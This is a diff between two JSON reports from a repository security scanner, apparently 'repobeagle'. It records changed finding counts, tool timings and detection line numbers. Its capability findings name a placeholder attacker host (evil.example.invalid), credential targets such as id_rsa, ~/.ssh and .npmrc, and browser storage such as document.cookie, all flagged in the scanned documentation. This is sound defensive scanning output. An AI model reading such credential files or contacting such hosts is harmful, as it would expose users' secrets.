@@ -1,60 +1,60 @@
 {
   "version": "1.206.0",
   "verdict": "YELLOW",
-  "why": "No critical issues; 131 high, 137 medium, 949 low findings worth a look",
+  "why": "No critical issues; 131 high, 137 medium, 953 low findings worth a look",
   "counts": {
     "critical": 0,
     "high": 131,
     "medium": 137,
-    "low": 949,
-    "info": 227
+    "low": 953,
+    "info": 226
   },
   "meta": {
     "target": ".",
     "ref": null,
     "commit": null,
     "origin": "local://.",
-    "resolved_revision": "sha256:64740b21a096b44d03a5ca3d9e37a9fa8ec19bf839f8f7870600238a61055093",
-    "artifact_digest": "sha256:64740b21a096b44d03a5ca3d9e37a9fa8ec19bf839f8f7870600238a61055093",
-    "manifest_digest": "sha256:64740b21a096b44d03a5ca3d9e37a9fa8ec19bf839f8f7870600238a61055093",
+    "resolved_revision": "sha256:451ff4a7ac761923fa4cacab69267bcacb7bcb72144368d360f318ee0e3129b1",
+    "artifact_digest": "sha256:451ff4a7ac761923fa4cacab69267bcacb7bcb72144368d360f318ee0e3129b1",
+    "manifest_digest": "sha256:451ff4a7ac761923fa4cacab69267bcacb7bcb72144368d360f318ee0e3129b1",
     "fetched_via": "local path (copied)",
     "mode": "docker (--network none, read-only)",
     "profile": "balanced",
-    "files": 436,
-    "seconds": 49.1,
-    "scanned_at": "2026-12-19T10:07:53Z",
+    "files": 434,
+    "seconds": 52.5,
+    "scanned_at": "2026-12-19T12:49:12Z",
     "tools": {
       "semgrep": {
         "findings": 0,
-        "seconds": 3.7,
+        "seconds": 3.8,
         "ok": true,
         "status": "completed",
         "version": "1.189.0"
       },
       "guarddog": {
         "findings": 30,
-        "seconds": 1.7,
+        "seconds": 1.8,
         "ok": true,
         "status": "completed",
         "version": "3.2.0"
       },
       "bandit": {
-        "findings": 896,
-        "seconds": 7.6,
+        "findings": 899,
+        "seconds": 8.5,
         "ok": true,
         "status": "completed",
         "version": "1.9.4"
       },
       "agent-checks": {
         "findings": 543,
-        "seconds": 19.2,
+        "seconds": 18.1,
         "ok": true,
-        "files": 436,
+        "files": 434,
         "status": "completed"
       },
       "osv-scanner": {
         "findings": 12,
-        "seconds": 6.5,
+        "seconds": 9.5,
         "ok": true,
         "version": "2.7.0"
       }
@@ -157,8 +157,8 @@
         "critical": 0,
         "high": 131,
         "medium": 137,
-        "low": 947,
-        "info": 225
+        "low": 951,
+        "info": 224
       },
       "unowned": {
         "critical": 0,
@@ -187,8 +187,8 @@
           "critical": 19,
           "high": 127,
           "medium": 146,
-          "low": 948,
-          "info": 227
+          "low": 952,
+          "info": 226
         },
         "tiny-math": {
           "critical": 0,
@@ -207,7 +207,7 @@
       }
     },
     "capabilities": {
-      "files": 436,
+      "files": 434,
       "network": [
         {
           "value": "huggingface.co",
@@ -262,7 +262,7 @@
         {
           "value": "evil.example.invalid",
           "file": "REFERENCE.md",
-          "line": 622,
+          "line": 649,
           "count": 20,
           "doc": true,
           "test": false,
@@ -712,7 +712,7 @@
         {
           "value": "example.com",
           "file": "REFERENCE.md",
-          "line": 251,
+          "line": 278,
           "count": 3,
           "doc": true,
           "test": false,
@@ -824,7 +824,7 @@
         {
           "value": "id_rsa",
           "file": "REFERENCE.md",
-          "line": 625,
+          "line": 652,
           "count": 16,
           "doc": true,
           "test": false,
@@ -844,7 +844,7 @@
         {
           "value": ".npmrc",
           "file": "README.md",
-          "line": 154,
+          "line": 155,
           "count": 10,
           "doc": true,
           "test": false,
@@ -864,7 +864,7 @@
         {
           "value": "~/.ssh",
           "file": "REFERENCE.md",
-          "line": 348,
+          "line": 375,
           "count": 8,
           "doc": true,
           "test": false,
@@ -874,7 +874,7 @@
         {
           "value": ".ssh",
           "file": "REFERENCE.md",
-          "line": 625,
+          "line": 652,
           "count": 7,
           "doc": true,
           "test": false,
@@ -894,7 +894,7 @@
         {
           "value": "homedir()",
           "file": "REFERENCE.md",
-          "line": 625,
+          "line": 652,
           "count": 5,
           "doc": true,
           "test": false,
@@ -957,7 +957,7 @@
           "value": "subprocess.run",
           "file": ".github/workflows/index.yml",
           "line": 134,
-          "count": 272,
+          "count": 273,
           "doc": false,
           "test": false,
           "verified": false,
@@ -996,7 +996,7 @@
         {
           "value": "child_process",
           "file": "REFERENCE.md",
-          "line": 573,
+          "line": 600,
           "count": 10,
           "doc": true,
           "test": false,
@@ -1006,7 +1006,7 @@
         {
           "value": "os.system",
           "file": "REFERENCE.md",
-          "line": 583,
+          "line": 610,
           "count": 9,
           "doc": true,
           "test": false,
@@ -1016,8 +1016,8 @@
         {
           "value": "subprocess.call",
           "file": "repobeagle/cli.py",
-          "line": 9377,
-          "count": 8,
+          "line": 9374,
+          "count": 6,
           "doc": false,
           "test": false,
           "verified": false,
@@ -1096,6 +1096,16 @@
           "source": "static"
         },
         {
+          "value": "BEAGLE_IMAGE",
+          "file": "repobeagle/cli.py",
+          "line": 9481,
+          "count": 7,
+          "doc": false,
+          "test": false,
+          "verified": false,
+          "source": "static"
+        },
+        {
           "value": "XDG_STATE_HOME",
           "file": "repobeagle/intelligence.py",
           "line": 241,
@@ -1110,16 +1120,6 @@
           "file": "repobeagle/app.py",
           "line": 238,
           "count": 6,
-          "doc": false,
-          "test": false,
-          "verified": false,
-          "source": "static"
-        },
-        {
-          "value": "BEAGLE_IMAGE",
-          "file": "repobeagle/cli.py",
-          "line": 9471,
-          "count": 5,
           "doc": false,
           "test": false,
           "verified": false,
@@ -1170,16 +1170,6 @@
           "file": "repobeagle/cli.py",
           "line": 7916,
           "count": 4,
-          "doc": false,
-          "test": false,
-          "verified": false,
-          "source": "static"
-        },
-        {
-          "value": "BEAGLE_BIN",
-          "file": "repobeagle/cli.py",
-          "line": 9382,
-          "count": 3,
           "doc": false,
           "test": false,
           "verified": false,
@@ -1436,6 +1426,16 @@
           "source": "static"
         },
         {
+          "value": "BEAGLE_BIN",
+          "file": "repobeagle/cli.py",
+          "line": 9430,
+          "count": 1,
+          "doc": false,
+          "test": false,
+          "verified": false,
+          "source": "static"
+        },
+        {
           "value": "BEAGLE_CARD_CHROME",
           "file": "repobeagle/card.py",
           "line": 59,
@@ -1640,7 +1640,7 @@
         {
           "value": "document.cookie",
           "file": "README.md",
-          "line": 100,
+          "line": 101,
           "count": 34,
           "doc": true,
           "test": false,
@@ -1650,7 +1650,7 @@
         {
           "value": "Set-Cookie",
           "file": "README.md",
-          "line": 100,
+          "line": 101,
           "count": 33,
           "doc": true,
           "test": false,
@@ -1660,7 +1660,7 @@
         {
           "value": "localStorage",
           "file": "README.md",
-          "line": 101,
+          "line": 102,
           "count": 26,
           "doc": true,
           "test": false,
@@ -1670,7 +1670,7 @@
         {
           "value": "sessionStorage",
           "file": "README.md",
-          "line": 101,
+          "line": 102,
           "count": 10,
           "doc": true,
           "test": false,
@@ -1680,7 +1680,7 @@
         {
           "value": "indexedDB",
           "file": "README.md",
-          "line": 101,
+          "line": 102,
           "count": 4,
           "doc": true,
           "test": false,
@@ -2385,16 +2385,6 @@
             }
           },
           {
-            "id": "artifact:docs/baseline.md",
-            "type": "artifact",
-            "label": "docs/baseline.md",
-            "attrs": {
-              "path": "docs/baseline.md",
-              "scope": "doc",
-              "lang": null
-            }
-          },
-          {
             "id": "artifact:docs/benchmark-linux-arm64.json",
             "type": "artifact",
             "label": "docs/benchmark-linux-arm64.json",
@@ -2410,26 +2400,6 @@
             "label": "docs/crypto-audit.md",
             "attrs": {
               "path": "docs/crypto-audit.md",
-              "scope": "doc",
-              "lang": null
-            }
-          },
-          {
-            "id": "artifact:docs/implementation-tracker.csv",
-            "type": "artifact",
-            "label": "docs/implementation-tracker.csv",
-            "attrs": {
-              "path": "docs/implementation-tracker.csv",
-              "scope": "doc",
-              "lang": null
-            }
-          },
-          {
-            "id": "artifact:docs/product-plan.md",
-            "type": "artifact",
-            "label": "docs/product-plan.md",
-            "attrs": {
-              "path": "docs/product-plan.md",
               "scope": "doc",
               "lang": null
             }
@@ -5945,6 +5915,16 @@
             }
           },
           {
+            "id": "artifact:tests/test_update.py",
+            "type": "artifact",
+            "label": "tests/test_update.py",
+            "attrs": {
+              "path": "tests/test_update.py",
+              "scope": "test",
+              "lang": "python"
+            }
+          },
+          {
             "id": "artifact:tests/test_watch.py",
             "type": "artifact",
             "label": "tests/test_watch.py",
@@ -7736,14 +7716,6 @@
             "id": "package:external:action:javierbits/repobeagle/.github/workflows/scan.yml@main",
             "type": "package",
             "label": "javierbits/repobeagle/.github/workflows/scan.yml@main",
-            "attrs": {
-              "external": true
-            }
-          },
-          {
-            "id": "package:external:action:javierbits/repobeagle/.github/workflows/scan.yml@v1.206.0",
-            "type": "package",
-            "label": "javierbits/repobeagle/.github/workflows/scan.yml@v1.206.0",
             "attrs": {
               "external": true
             }
@@ -9598,7 +9570,7 @@
             "rule_id": "cap-download",
             "span": {
               "file": "README.md",
-              "line": 141
+              "line": 142
             },
             "confidence": "medium",
             "scope": "doc",
@@ -9612,7 +9584,7 @@
             "rule_id": "cap-sensitive-read",
             "span": {
               "file": "README.md",
-              "line": 154
+              "line": 155
             },
             "confidence": "high",
             "scope": "doc",
@@ -9626,7 +9598,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "README.md",
-              "line": 173
+              "line": 174
             },
             "confidence": "low",
             "scope": "doc",
@@ -9640,7 +9612,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "README.md",
-              "line": 177
+              "line": 178
             },
             "confidence": "low",
             "scope": "doc",
@@ -9654,7 +9626,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "README.md",
-              "line": 68
+              "line": 69
             },
             "confidence": "low",
             "scope": "doc",
@@ -9668,7 +9640,7 @@
             "rule_id": "cap-network-host",
             "span": {
               "file": "REFERENCE.md",
-              "line": 622
+              "line": 649
             },
             "confidence": "medium",
             "scope": "doc",
@@ -9682,7 +9654,7 @@
             "rule_id": "cap-network-host",
             "span": {
               "file": "REFERENCE.md",
-              "line": 251
+              "line": 278
             },
             "confidence": "medium",
             "scope": "doc",
@@ -9696,7 +9668,7 @@
             "rule_id": "cap-network-host",
             "span": {
               "file": "REFERENCE.md",
-              "line": 406
+              "line": 433
             },
             "confidence": "medium",
             "scope": "doc",
@@ -9710,7 +9682,7 @@
             "rule_id": "cap-network-host",
             "span": {
               "file": "REFERENCE.md",
-              "line": 633
+              "line": 660
             },
             "confidence": "medium",
             "scope": "doc",
@@ -9724,7 +9696,7 @@
             "rule_id": "cap-network-host",
             "span": {
               "file": "REFERENCE.md",
-              "line": 636
+              "line": 663
             },
             "confidence": "medium",
             "scope": "doc",
@@ -9738,7 +9710,7 @@
             "rule_id": "cap-network-host",
             "span": {
               "file": "REFERENCE.md",
-              "line": 637
+              "line": 664
             },
             "confidence": "medium",
             "scope": "doc",
@@ -9752,7 +9724,7 @@
             "rule_id": "cap-network-host",
             "span": {
               "file": "REFERENCE.md",
-              "line": 638
+              "line": 665
             },
             "confidence": "medium",
             "scope": "doc",
@@ -9766,7 +9738,7 @@
             "rule_id": "cap-network-host",
             "span": {
               "file": "REFERENCE.md",
-              "line": 639
+              "line": 666
             },
             "confidence": "medium",
             "scope": "doc",
@@ -9780,7 +9752,7 @@
             "rule_id": "cap-network-host",
             "span": {
               "file": "REFERENCE.md",
-              "line": 640
+              "line": 667
             },
             "confidence": "medium",
             "scope": "doc",
@@ -9794,7 +9766,7 @@
             "rule_id": "cap-network-host",
             "span": {
               "file": "REFERENCE.md",
-              "line": 641
+              "line": 668
             },
             "confidence": "medium",
             "scope": "doc",
@@ -9808,7 +9780,7 @@
             "rule_id": "cap-network-host",
             "span": {
               "file": "REFERENCE.md",
-              "line": 761
+              "line": 788
             },
             "confidence": "medium",
             "scope": "doc",
@@ -9836,7 +9808,7 @@
             "rule_id": "cap-network-host",
             "span": {
               "file": "REFERENCE.md",
-              "line": 498
+              "line": 525
             },
             "confidence": "medium",
             "scope": "doc",
@@ -9850,7 +9822,7 @@
             "rule_id": "cap-network-host",
             "span": {
               "file": "REFERENCE.md",
-              "line": 499
+              "line": 526
             },
             "confidence": "medium",
             "scope": "doc",
@@ -9864,7 +9836,7 @@
             "rule_id": "cap-network-host",
             "span": {
               "file": "REFERENCE.md",
-              "line": 498
+              "line": 525
             },
             "confidence": "medium",
             "scope": "doc",
@@ -9878,7 +9850,7 @@
             "rule_id": "cap-network-host",
             "span": {
               "file": "REFERENCE.md",
-              "line": 499
+              "line": 526
             },
             "confidence": "medium",
             "scope": "doc",
@@ -9892,7 +9864,7 @@
             "rule_id": "cap-network-host",
             "span": {
               "file": "REFERENCE.md",
-              "line": 281
+              "line": 308
             },
             "confidence": "medium",
             "scope": "doc",
@@ -9906,7 +9878,7 @@
             "rule_id": "cap-download",
             "span": {
               "file": "REFERENCE.md",
-              "line": 240
+              "line": 267
             },
             "confidence": "medium",
             "scope": "doc",
@@ -9920,7 +9892,7 @@
             "rule_id": "cap-download",
             "span": {
               "file": "REFERENCE.md",
-              "line": 250
+              "line": 277
             },
             "confidence": "medium",
             "scope": "doc",
@@ -9934,7 +9906,7 @@
             "rule_id": "cap-download",
             "span": {
               "file": "REFERENCE.md",
-              "line": 255
+              "line": 282
             },
             "confidence": "medium",
             "scope": "doc",
@@ -9948,7 +9920,7 @@
             "rule_id": "cap-download",
             "span": {
               "file": "REFERENCE.md",
-              "line": 256
+              "line": 283
             },
             "confidence": "medium",
             "scope": "doc",
@@ -9962,7 +9934,7 @@
             "rule_id": "cap-download",
             "span": {
               "file": "REFERENCE.md",
-              "line": 257
+              "line": 284
             },
             "confidence": "medium",
             "scope": "doc",
@@ -9976,7 +9948,7 @@
             "rule_id": "cap-download",
             "span": {
               "file": "REFERENCE.md",
-              "line": 573
+              "line": 600
             },
             "confidence": "medium",
             "scope": "doc",
@@ -9990,7 +9962,7 @@
             "rule_id": "cap-download",
             "span": {
               "file": "REFERENCE.md",
-              "line": 584
+              "line": 611
             },
             "confidence": "medium",
             "scope": "doc",
@@ -10004,7 +9976,7 @@
             "rule_id": "cap-download",
             "span": {
               "file": "REFERENCE.md",
-              "line": 587
+              "line": 614
             },
             "confidence": "medium",
             "scope": "doc",
@@ -10018,7 +9990,7 @@
             "rule_id": "cap-download",
             "span": {
               "file": "REFERENCE.md",
-              "line": 588
+              "line": 615
             },
             "confidence": "medium",
             "scope": "doc",
@@ -10032,7 +10004,7 @@
             "rule_id": "cap-download",
             "span": {
               "file": "REFERENCE.md",
-              "line": 622
+              "line": 649
             },
             "confidence": "medium",
             "scope": "doc",
@@ -10046,7 +10018,7 @@
             "rule_id": "cap-download",
             "span": {
               "file": "REFERENCE.md",
-              "line": 65
+              "line": 698
             },
             "confidence": "medium",
             "scope": "doc",
@@ -10060,7 +10032,7 @@
             "rule_id": "cap-download",
             "span": {
               "file": "REFERENCE.md",
-              "line": 671
+              "line": 704
             },
             "confidence": "medium",
             "scope": "doc",
@@ -10074,7 +10046,7 @@
             "rule_id": "cap-download",
             "span": {
               "file": "REFERENCE.md",
-              "line": 677
+              "line": 91
             },
             "confidence": "medium",
             "scope": "doc",
@@ -10088,7 +10060,7 @@
             "rule_id": "cap-sensitive-read",
             "span": {
               "file": "REFERENCE.md",
-              "line": 672
+              "line": 699
             },
             "confidence": "high",
             "scope": "doc",
@@ -10102,7 +10074,7 @@
             "rule_id": "cap-sensitive-read",
             "span": {
               "file": "REFERENCE.md",
-              "line": 625
+              "line": 652
             },
             "confidence": "high",
             "scope": "doc",
@@ -10116,7 +10088,7 @@
             "rule_id": "cap-sensitive-read",
             "span": {
               "file": "REFERENCE.md",
-              "line": 348
+              "line": 375
             },
             "confidence": "high",
             "scope": "doc",
@@ -10130,7 +10102,7 @@
             "rule_id": "cap-sensitive-read",
             "span": {
               "file": "REFERENCE.md",
-              "line": 581
+              "line": 608
             },
             "confidence": "high",
             "scope": "doc",
@@ -10144,7 +10116,7 @@
             "rule_id": "cap-sensitive-read",
             "span": {
               "file": "REFERENCE.md",
-              "line": 671
+              "line": 698
             },
             "confidence": "high",
             "scope": "doc",
@@ -10158,7 +10130,7 @@
             "rule_id": "cap-startup",
             "span": {
               "file": "REFERENCE.md",
-              "line": 563
+              "line": 590
             },
             "confidence": "medium",
             "scope": "doc",
@@ -10172,7 +10144,7 @@
             "rule_id": "cap-spawn",
             "span": {
               "file": "REFERENCE.md",
-              "line": 573
+              "line": 600
             },
             "confidence": "medium",
             "scope": "doc",
@@ -10186,7 +10158,7 @@
             "rule_id": "cap-spawn",
             "span": {
               "file": "REFERENCE.md",
-              "line": 583
+              "line": 610
             },
             "confidence": "medium",
             "scope": "doc",
@@ -10200,7 +10172,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "REFERENCE.md",
-              "line": 107
+              "line": 133
             },
             "confidence": "low",
             "scope": "doc",
@@ -10214,7 +10186,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "REFERENCE.md",
-              "line": 129
+              "line": 155
             },
             "confidence": "low",
             "scope": "doc",
@@ -10228,7 +10200,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "REFERENCE.md",
-              "line": 165
+              "line": 191
             },
             "confidence": "low",
             "scope": "doc",
@@ -10242,7 +10214,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "REFERENCE.md",
-              "line": 166
+              "line": 192
             },
             "confidence": "low",
             "scope": "doc",
@@ -10256,7 +10228,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "REFERENCE.md",
-              "line": 204
+              "line": 230
             },
             "confidence": "low",
             "scope": "doc",
@@ -10270,63 +10242,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "REFERENCE.md",
-              "line": 231
-            },
-            "confidence": "low",
-            "scope": "doc",
-            "resolution": "resolved"
-          },
-          {
-            "src": "artifact:REFERENCE.md",
-            "dst": "resource:filesystem",
-            "type": "writes",
-            "evidence": "inferred",
-            "rule_id": "cap-write",
-            "span": {
-              "file": "REFERENCE.md",
-              "line": 233
-            },
-            "confidence": "low",
-            "scope": "doc",
-            "resolution": "resolved"
-          },
-          {
-            "src": "artifact:REFERENCE.md",
-            "dst": "resource:filesystem",
-            "type": "writes",
-            "evidence": "inferred",
-            "rule_id": "cap-write",
-            "span": {
-              "file": "REFERENCE.md",
-              "line": 255
-            },
-            "confidence": "low",
-            "scope": "doc",
-            "resolution": "resolved"
-          },
-          {
-            "src": "artifact:REFERENCE.md",
-            "dst": "resource:filesystem",
-            "type": "writes",
-            "evidence": "inferred",
-            "rule_id": "cap-write",
-            "span": {
-              "file": "REFERENCE.md",
-              "line": 256
-            },
-            "confidence": "low",
-            "scope": "doc",
-            "resolution": "resolved"
-          },
-          {
-            "src": "artifact:REFERENCE.md",
-            "dst": "resource:filesystem",
-            "type": "writes",
-            "evidence": "inferred",
-            "rule_id": "cap-write",
-            "span": {
-              "file": "REFERENCE.md",
-              "line": 257
+              "line": 258
             },
             "confidence": "low",
             "scope": "doc",
@@ -10354,21 +10270,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "REFERENCE.md",
-              "line": 264
-            },
-            "confidence": "low",
-            "scope": "doc",
-            "resolution": "resolved"
-          },
-          {
-            "src": "artifact:REFERENCE.md",
-            "dst": "resource:filesystem",
-            "type": "writes",
-            "evidence": "inferred",
-            "rule_id": "cap-write",
-            "span": {
-              "file": "REFERENCE.md",
-              "line": 268
+              "line": 260
             },
             "confidence": "low",
             "scope": "doc",
@@ -10410,7 +10312,77 @@
             "rule_id": "cap-write",
             "span": {
               "file": "REFERENCE.md",
+              "line": 282
+            },
+            "confidence": "low",
+            "scope": "doc",
+            "resolution": "resolved"
+          },
+          {
+            "src": "artifact:REFERENCE.md",
+            "dst": "resource:filesystem",
+            "type": "writes",
+            "evidence": "inferred",
+            "rule_id": "cap-write",
+            "span": {
+              "file": "REFERENCE.md",
+              "line": 283
+            },
+            "confidence": "low",
+            "scope": "doc",
+            "resolution": "resolved"
+          },
+          {
+            "src": "artifact:REFERENCE.md",
+            "dst": "resource:filesystem",
+            "type": "writes",
+            "evidence": "inferred",
+            "rule_id": "cap-write",
+            "span": {
+              "file": "REFERENCE.md",
+              "line": 284
+            },
+            "confidence": "low",
+            "scope": "doc",
+            "resolution": "resolved"
+          },
+          {
+            "src": "artifact:REFERENCE.md",
+            "dst": "resource:filesystem",
+            "type": "writes",
+            "evidence": "inferred",
+            "rule_id": "cap-write",
+            "span": {
+              "file": "REFERENCE.md",
               "line": 28
+            },
+            "confidence": "low",
+            "scope": "doc",
+            "resolution": "resolved"
+          },
+          {
+            "src": "artifact:REFERENCE.md",
+            "dst": "resource:filesystem",
+            "type": "writes",
+            "evidence": "inferred",
+            "rule_id": "cap-write",
+            "span": {
+              "file": "REFERENCE.md",
+              "line": 291
+            },
+            "confidence": "low",
+            "scope": "doc",
+            "resolution": "resolved"
+          },
+          {
+            "src": "artifact:REFERENCE.md",
+            "dst": "resource:filesystem",
+            "type": "writes",
+            "evidence": "inferred",
+            "rule_id": "cap-write",
+            "span": {
+              "file": "REFERENCE.md",
+              "line": 295
             },
             "confidence": "low",
             "scope": "doc",
@@ -10466,20 +10438,6 @@
             "rule_id": "cap-write",
             "span": {
               "file": "REFERENCE.md",
-              "line": 328
-            },
-            "confidence": "low",
-            "scope": "doc",
-            "resolution": "resolved"
-          },
-          {
-            "src": "artifact:REFERENCE.md",
-            "dst": "resource:filesystem",
-            "type": "writes",
-            "evidence": "inferred",
-            "rule_id": "cap-write",
-            "span": {
-              "file": "REFERENCE.md",
               "line": 32
             },
             "confidence": "low",
@@ -10494,7 +10452,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "REFERENCE.md",
-              "line": 337
+              "line": 355
             },
             "confidence": "low",
             "scope": "doc",
@@ -10508,7 +10466,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "REFERENCE.md",
-              "line": 342
+              "line": 364
             },
             "confidence": "low",
             "scope": "doc",
@@ -10522,7 +10480,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "REFERENCE.md",
-              "line": 379
+              "line": 369
             },
             "confidence": "low",
             "scope": "doc",
@@ -10536,7 +10494,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "REFERENCE.md",
-              "line": 384
+              "line": 406
             },
             "confidence": "low",
             "scope": "doc",
@@ -10550,7 +10508,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "REFERENCE.md",
-              "line": 46
+              "line": 411
             },
             "confidence": "low",
             "scope": "doc",
@@ -10564,7 +10522,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "REFERENCE.md",
-              "line": 502
+              "line": 529
             },
             "confidence": "low",
             "scope": "doc",
@@ -10578,7 +10536,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "REFERENCE.md",
-              "line": 507
+              "line": 534
             },
             "confidence": "low",
             "scope": "doc",
@@ -10592,7 +10550,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "REFERENCE.md",
-              "line": 557
+              "line": 584
             },
             "confidence": "low",
             "scope": "doc",
@@ -10606,7 +10564,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "REFERENCE.md",
-              "line": 558
+              "line": 585
             },
             "confidence": "low",
             "scope": "doc",
@@ -10620,7 +10578,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "REFERENCE.md",
-              "line": 567
+              "line": 594
             },
             "confidence": "low",
             "scope": "doc",
@@ -10634,7 +10592,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "REFERENCE.md",
-              "line": 589
+              "line": 616
             },
             "confidence": "low",
             "scope": "doc",
@@ -10648,7 +10606,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "REFERENCE.md",
-              "line": 625
+              "line": 652
             },
             "confidence": "low",
             "scope": "doc",
@@ -10662,7 +10620,21 @@
             "rule_id": "cap-write",
             "span": {
               "file": "REFERENCE.md",
-              "line": 751
+              "line": 72
+            },
+            "confidence": "low",
+            "scope": "doc",
+            "resolution": "resolved"
+          },
+          {
+            "src": "artifact:REFERENCE.md",
+            "dst": "resource:filesystem",
+            "type": "writes",
+            "evidence": "inferred",
+            "rule_id": "cap-write",
+            "span": {
+              "file": "REFERENCE.md",
+              "line": 778
             },
             "confidence": "low",
             "scope": "doc",
@@ -12685,48 +12657,6 @@
             "resolution": "resolved"
           },
           {
-            "src": "artifact:docs/implementation-tracker.csv",
-            "dst": "action:downloads:download",
-            "type": "downloads",
-            "evidence": "inferred",
-            "rule_id": "cap-download",
-            "span": {
-              "file": "docs/implementation-tracker.csv",
-              "line": 24
-            },
-            "confidence": "medium",
-            "scope": "doc",
-            "resolution": "resolved"
-          },
-          {
-            "src": "artifact:docs/product-plan.md",
-            "dst": "resource:filesystem",
-            "type": "writes",
-            "evidence": "inferred",
-            "rule_id": "cap-write",
-            "span": {
-              "file": "docs/product-plan.md",
-              "line": 122
-            },
-            "confidence": "low",
-            "scope": "doc",
-            "resolution": "resolved"
-          },
-          {
-            "src": "artifact:docs/product-plan.md",
-            "dst": "resource:filesystem",
-            "type": "writes",
-            "evidence": "inferred",
-            "rule_id": "cap-write",
-            "span": {
-              "file": "docs/product-plan.md",
-              "line": 123
-            },
-            "confidence": "low",
-            "scope": "doc",
-            "resolution": "resolved"
-          },
-          {
             "src": "artifact:docs/protection.md",
             "dst": "external:code.claude.com",
             "type": "contacts",
@@ -12779,48 +12709,6 @@
               "line": 43
             },
             "confidence": "medium",
-            "scope": "doc",
-            "resolution": "resolved"
-          },
-          {
-            "src": "artifact:docs/safety-release-notes.md",
-            "dst": "action:downloads:download",
-            "type": "downloads",
-            "evidence": "inferred",
-            "rule_id": "cap-download",
-            "span": {
-              "file": "docs/safety-release-notes.md",
-              "line": 187
-            },
-            "confidence": "medium",
-            "scope": "doc",
-            "resolution": "resolved"
-          },
-          {
-            "src": "artifact:docs/safety-release-notes.md",
-            "dst": "resource:filesystem",
-            "type": "writes",
-            "evidence": "inferred",
-            "rule_id": "cap-write",
-            "span": {
-              "file": "docs/safety-release-notes.md",
-              "line": 234
-            },
-            "confidence": "low",
-            "scope": "doc",
-            "resolution": "resolved"
-          },
-          {
-            "src": "artifact:docs/safety-release-notes.md",
-            "dst": "resource:filesystem",
-            "type": "writes",
-            "evidence": "inferred",
-            "rule_id": "cap-write",
-            "span": {
-              "file": "docs/safety-release-notes.md",
-              "line": 360
-            },
-            "confidence": "low",
             "scope": "doc",
             "resolution": "resolved"
           },
@@ -13406,7 +13294,7 @@
             "rule_id": "cap-network-host",
             "span": {
               "file": "install.sh",
-              "line": 103
+              "line": 104
             },
             "confidence": "medium",
             "scope": "code",
@@ -13420,7 +13308,7 @@
             "rule_id": "cap-network-host",
             "span": {
               "file": "install.sh",
-              "line": 134
+              "line": 111
             },
             "confidence": "medium",
             "scope": "code",
@@ -13434,7 +13322,7 @@
             "rule_id": "cap-network-host",
             "span": {
               "file": "install.sh",
-              "line": 157
+              "line": 142
             },
             "confidence": "medium",
             "scope": "code",
@@ -13448,7 +13336,7 @@
             "rule_id": "cap-network-host",
             "span": {
               "file": "install.sh",
-              "line": 96
+              "line": 166
             },
             "confidence": "medium",
             "scope": "code",
@@ -13462,7 +13350,7 @@
             "rule_id": "cap-download",
             "span": {
               "file": "install.sh",
-              "line": 56
+              "line": 64
             },
             "confidence": "medium",
             "scope": "code",
@@ -13476,7 +13364,7 @@
             "rule_id": "cap-download",
             "span": {
               "file": "install.sh",
-              "line": 60
+              "line": 68
             },
             "confidence": "medium",
             "scope": "code",
@@ -13504,7 +13392,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "install.sh",
-              "line": 101
+              "line": 102
             },
             "confidence": "low",
             "scope": "code",
@@ -13518,7 +13406,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "install.sh",
-              "line": 128
+              "line": 109
             },
             "confidence": "low",
             "scope": "code",
@@ -13546,7 +13434,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "install.sh",
-              "line": 130
+              "line": 136
             },
             "confidence": "low",
             "scope": "code",
@@ -13560,7 +13448,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "install.sh",
-              "line": 143
+              "line": 138
             },
             "confidence": "low",
             "scope": "code",
@@ -13574,7 +13462,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "install.sh",
-              "line": 39
+              "line": 151
             },
             "confidence": "low",
             "scope": "code",
@@ -13588,7 +13476,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "install.sh",
-              "line": 44
+              "line": 47
             },
             "confidence": "low",
             "scope": "code",
@@ -13602,7 +13490,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "install.sh",
-              "line": 65
+              "line": 52
             },
             "confidence": "low",
             "scope": "code",
@@ -13616,7 +13504,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "install.sh",
-              "line": 68
+              "line": 73
             },
             "confidence": "low",
             "scope": "code",
@@ -13644,20 +13532,6 @@
             "rule_id": "cap-write",
             "span": {
               "file": "install.sh",
-              "line": 82
-            },
-            "confidence": "low",
-            "scope": "code",
-            "resolution": "resolved"
-          },
-          {
-            "src": "artifact:install.sh",
-            "dst": "resource:filesystem",
-            "type": "writes",
-            "evidence": "inferred",
-            "rule_id": "cap-write",
-            "span": {
-              "file": "install.sh",
               "line": 84
             },
             "confidence": "low",
@@ -13672,7 +13546,21 @@
             "rule_id": "cap-write",
             "span": {
               "file": "install.sh",
-              "line": 94
+              "line": 90
+            },
+            "confidence": "low",
+            "scope": "code",
+            "resolution": "resolved"
+          },
+          {
+            "src": "artifact:install.sh",
+            "dst": "resource:filesystem",
+            "type": "writes",
+            "evidence": "inferred",
+            "rule_id": "cap-write",
+            "span": {
+              "file": "install.sh",
+              "line": 92
             },
             "confidence": "low",
             "scope": "code",
@@ -13770,7 +13658,7 @@
             "rule_id": "cap-import",
             "span": {
               "file": "repobeagle/__init__.py",
-              "line": 305
+              "line": 304
             },
